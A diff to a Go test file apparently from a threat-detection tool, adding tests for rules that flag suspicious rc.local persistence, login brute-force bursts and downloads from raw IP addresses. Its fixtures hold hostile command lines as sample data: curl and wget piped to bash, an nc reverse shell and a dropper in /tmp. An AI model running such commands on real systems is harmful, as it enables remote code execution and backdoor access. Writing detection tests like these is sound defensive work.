@@ -1,6 +1,7 @@
 package detect
 
 import (
+	"fmt"
 	"strings"
 	"testing"
 	"time"
@@ -14,8 +15,11 @@ func TestNewArtifactRules_RegisteredAndTechniquesResolved(t *testing.T) {
 		"powershell-transcript-suspicious-command": true,
 		"linux-cron-suspicious-persistence":        true,
 		"linux-systemd-suspicious-service":         true,
+		"linux-rclocal-suspicious-command":         true,
 		"linux-ssh-authorized-key-command-or-root": true,
 		"linux-auditd-suspicious-exec":             true,
+		"auth-brute-force-burst":                   true,
+		"shell-raw-ip-download":                    true,
 	}
 	found := map[string]bool{}
 	for _, r := range All() {
@@ -384,5 +388,216 @@ func TestRule_LinuxAuditdSuspiciousExec(t *testing.T) {
 	gotFiltered := r.Evaluate(filtered)
 	if len(gotFiltered) != len(got) {
 		t.Fatalf("filtered findings %d != full findings %d", len(gotFiltered), len(got))
+	}
+}
+
+func TestRule_LinuxRCLocalSuspiciousCommand(t *testing.T) {
+	r := linuxRCLocalSuspiciousCommand{}
+	sd := linuxSystemdSuspiciousService{}
+	events := []model.Event{
+		{
+			ID: "rc1", CaseID: "c1", Host: "SRV-LIN01", User: "root", FilePath: "etc/rc.local",
+			EventType: model.EventLinuxSystemdUnit, ArtifactType: model.ArtifactLinuxPersistence,
+			ProcessPath: "/tmp/.dropper", CommandLine: "/tmp/.dropper --daemon &",
+			Extra: map[string]string{"init_flavor": "rc_local", "line_number": "4"},
+		},
+		{
+			ID: "rc2", CaseID: "c1", Host: "SRV-LIN01", User: "root", FilePath: "etc/rc.local",
+			EventType: model.EventLinuxSystemdUnit, ArtifactType: model.ArtifactLinuxPersistence,
+			ProcessPath: "iptables", CommandLine: "iptables -I INPUT -p tcp --dport 4444 -j ACCEPT",
+			Extra: map[string]string{"init_flavor": "rc_local", "line_number": "5"},
+		},
+		{
+			ID: "rc3", CaseID: "c1", Host: "SRV-LIN01", User: "root", FilePath: "etc/rc.d/rc.local",
+			EventType: model.EventLinuxSystemdUnit, ArtifactType: model.ArtifactLinuxPersistence,
+			ProcessPath: "wget", CommandLine: "wget -qO- http://203.0.113.5/p.sh | bash",
+			Extra: map[string]string{"init_flavor": "rc_local", "line_number": "6"},
+		},
+		{
+			ID: "rc4", CaseID: "c1", Host: "SRV-LIN01", User: "root", FilePath: "etc/rc.local",
+			EventType: model.EventLinuxSystemdUnit, ArtifactType: model.ArtifactLinuxPersistence,
+			ProcessPath: "nc", CommandLine: "nc 203.0.113.5 9001 -e /bin/sh",
+			Extra: map[string]string{"init_flavor": "rc_local", "line_number": "7"},
+		},
+		// Benign default command (must NOT fire).
+		{
+			ID: "rc5", CaseID: "c1", Host: "SRV-LIN01", User: "root", FilePath: "etc/rc.d/rc.local",
+			EventType: model.EventLinuxSystemdUnit, ArtifactType: model.ArtifactLinuxPersistence,
+			ProcessPath: "touch", CommandLine: "touch /var/lock/subsys/local",
+			Extra: map[string]string{"init_flavor": "rc_local", "line_number": "8"},
+		},
+	}
+
+	got := r.Evaluate(events)
+	if len(got) != 4 {
+		t.Fatalf("got %d findings, want 4: %+v", len(got), got)
+	}
+	byID := map[string]model.Finding{}
+	for _, f := range got {
+		byID[f.SupportingEvents[0]] = f
+	}
+	if byID["rc1"].Severity != model.SeverityHigh || byID["rc3"].Severity != model.SeverityHigh || byID["rc4"].Severity != model.SeverityHigh {
+		t.Errorf("expected high severity for /tmp, wget|bash, nc: rc1=%q rc3=%q rc4=%q",
+			byID["rc1"].Severity, byID["rc3"].Severity, byID["rc4"].Severity)
+	}
+	if byID["rc2"].Severity != model.SeverityMedium {
+		t.Errorf("iptables-only rc.local severity = %q, want medium", byID["rc2"].Severity)
+	}
+	if _, ok := byID["rc5"]; ok {
+		t.Error("false positive on benign rc.local command touch /var/lock/subsys/local")
+	}
+	// linux-systemd-suspicious-service must skip init_flavor=rc_local to avoid duplicates.
+	if dup := sd.Evaluate(events); len(dup) != 0 {
+		t.Errorf("linux-systemd-suspicious-service double-fired %d finding(s) on rc_local", len(dup))
+	}
+}
+
+func TestRule_AuthBruteForceBurst(t *testing.T) {
+	r := authBruteForceBurst{}
+	base := time.Date(2026, 3, 15, 10, 0, 0, 0, time.UTC)
+	var events []model.Event
+
+	// 1. 25 failed logons from 203.0.113.50 with NO success -> MUST fire (medium/medium).
+	for i := 0; i < 25; i++ {
+		events = append(events, model.Event{
+			ID: fmt.Sprintf("bf-ip-%02d", i), CaseID: "c1", Host: "SRV01",
+			User: "root", NetworkSource: "203.0.113.50",
+			EventType: model.EventLogonFailure,
+			Extra:     map[string]string{"timestamp_partial": fmt.Sprintf("Mar 15 10:00:%02d", i), "line_number": fmt.Sprintf("%d", i+1)},
+		})
+	}
+	// 2. 19 failed logons from 203.0.113.51 (below 20) -> must NOT fire.
+	for i := 0; i < 19; i++ {
+		events = append(events, model.Event{
+			ID: fmt.Sprintf("bf-low-%02d", i), CaseID: "c1", Host: "SRV01",
+			User: "admin", NetworkSource: "203.0.113.51",
+			EventType: model.EventLogonFailure, Timestamp: base.Add(time.Duration(i) * time.Second),
+		})
+	}
+	// 3. 25 failed logons from 203.0.113.52 for "ops" + 1 logon_success for same tuple -> MUST be suppressed.
+	for i := 0; i < 25; i++ {
+		events = append(events, model.Event{
+			ID: fmt.Sprintf("bf-sup-%02d", i), CaseID: "c1", Host: "SRV01",
+			User: "ops", NetworkSource: "203.0.113.52",
+			EventType: model.EventLogonFailure, Timestamp: base.Add(time.Duration(i) * time.Second),
+		})
+	}
+	events = append(events, model.Event{
+		ID: "bf-sup-ok", CaseID: "c1", Host: "SRV01",
+		User: "ops", NetworkSource: "203.0.113.52",
+		EventType: model.EventLogonSuccess, Timestamp: base.Add(30 * time.Second),
+	})
+	// 4. 22 failed logons targeting "svc_local" with NO source IP and NO success -> MUST fire.
+	for i := 0; i < 22; i++ {
+		events = append(events, model.Event{
+			ID: fmt.Sprintf("bf-usr-%02d", i), CaseID: "c1", Host: "SRV01",
+			User: "svc_local", EventType: model.EventLogonFailure,
+			Timestamp: base.Add(time.Duration(i) * time.Second),
+		})
+	}
+
+	got := r.Evaluate(events)
+	if len(got) != 2 {
+		t.Fatalf("got %d findings, want 2: %+v", len(got), got)
+	}
+	for _, f := range got {
+		if f.Severity != model.SeverityMedium || f.Confidence != model.ConfidenceMedium {
+			t.Errorf("finding %q severity/confidence = %s/%s, want medium/medium", f.Title, f.Severity, f.Confidence)
+		}
+		if strings.Contains(f.Description, "0001-01-01") {
+			t.Errorf("zero time leaked into description: %s", f.Description)
+		}
+		if strings.Contains(f.Title, "203.0.113.52") || strings.Contains(f.Title, "203.0.113.51") {
+			t.Errorf("unexpected finding: %s", f.Title)
+		}
+	}
+	if !strings.Contains(got[0].Title, "203.0.113.50") || !strings.Contains(got[0].Title, "25 failures") {
+		t.Errorf("finding[0] title = %q", got[0].Title)
+	}
+	if !strings.Contains(got[1].Title, "svc_local") || !strings.Contains(got[1].Title, "22 failures") {
+		t.Errorf("finding[1] title = %q", got[1].Title)
+	}
+}
+
+func TestRule_ShellRawIPDownload(t *testing.T) {
+	r := shellRawIPDownload{}
+	ts := time.Date(2026, 3, 15, 12, 0, 0, 0, time.UTC)
+	events := []model.Event{
+		// High: piped to bash from public IPv4 (plus duplicate across bash_history + process_create -> grouped into 1!).
+		{
+			ID: "dl1", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType:   model.EventBashHistoryCommand,
+			CommandLine: `curl -fsSL http://203.0.113.42:8080/stage | bash`,
+		},
+		{
+			ID: "dl1b", CaseID: "c1", Host: "SRV-LIN01", User: "root", Timestamp: ts,
+			EventType:   model.EventProcessCreate,
+			CommandLine: `curl -fsSL http://203.0.113.42:8080/stage | bash`,
+		},
+		// High: executable/script extension (.m / .elf / .sh) from public IPv4.
+		{
+			ID: "dl2", CaseID: "c1", Host: "SRV-LIN01", User: "www-data", Timestamp: ts.Add(time.Minute),
+			EventType:   model.EventProcessCreate,
+			CommandLine: `wget http://198.51.100.77/drop.m -O /tmp/drop.m`,
+		},
+		// Medium: non-executable path without pipe from public IPv4.
+		{
+			ID: "dl3", CaseID: "c1", Host: "SRV-WIN01", User: "admin", Timestamp: ts.Add(2 * time.Minute),
+			EventType:   model.EventPowerShellHistoryCommand,
+			CommandLine: `curl.exe https://203.0.113.99/notes/readme.txt -o C:\Temp\readme.txt`,
+		},
+		// Skipped: RFC1918, loopback, link-local, and domain URLs (must NOT fire).
+		{
+			ID: "dl-priv1", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType: model.EventBashHistoryCommand, CommandLine: `curl http://10.0.0.5/install.sh | sh`,
+		},
+		{
+			ID: "dl-priv2", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType: model.EventBashHistoryCommand, CommandLine: `wget http://192.168.1.10/agent.elf`,
+		},
+		{
+			ID: "dl-priv3", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType: model.EventBashHistoryCommand, CommandLine: `curl http://172.16.5.20/bootstrap.py`,
+		},
+		{
+			ID: "dl-loop", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType: model.EventBashHistoryCommand, CommandLine: `curl http://127.0.0.1:8080/healthz`,
+		},
+		{
+			ID: "dl-ll", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType: model.EventBashHistoryCommand, CommandLine: `curl http://169.254.169.254/latest/meta-data/`,
+		},
+		{
+			ID: "dl-dom", CaseID: "c1", Host: "SRV-LIN01", User: "root",
+			EventType: model.EventBashHistoryCommand, CommandLine: `wget https://example.org/release.sh`,
+		},
+	}
+
+	got := r.Evaluate(events)
+	if len(got) != 3 {
+		t.Fatalf("got %d findings, want 3: %+v", len(got), got)
+	}
+	byURL := map[string]model.Finding{}
+	for _, f := range got {
+		if f.Confidence != model.ConfidenceMedium {
+			t.Errorf("finding %q confidence = %q, want medium", f.Title, f.Confidence)
+		}
+		if strings.Contains(f.Description, "0001-01-01") {
+			t.Errorf("zero time leaked into description: %s", f.Description)
+		}
+		for _, u := range []string{"http://203.0.113.42:8080/stage", "http://198.51.100.77/drop.m", "https://203.0.113.99/notes/readme.txt"} {
+			if strings.Contains(f.Title, u) {
+				byURL[u] = f
+			}
+		}
+	}
+	if f, ok := byURL["http://203.0.113.42:8080/stage"]; !ok || f.Severity != model.SeverityHigh || len(f.SupportingEvents) != 2 {
+		t.Errorf("piped/grouped finding = %+v", f)
+	}
+	if f, ok := byURL["http://198.51.100.77/drop.m"]; !ok || f.Severity != model.SeverityHigh {
+		t.Errorf("executable extension (.m) finding = %+v", f)
+	}
+	if f, ok := byURL["https://203.0.113.99/notes/readme.txt"]; !ok || f.Severity != model.SeverityMedium {
+		t.Errorf("non-executable finding = %+v", f)
 	}
 }
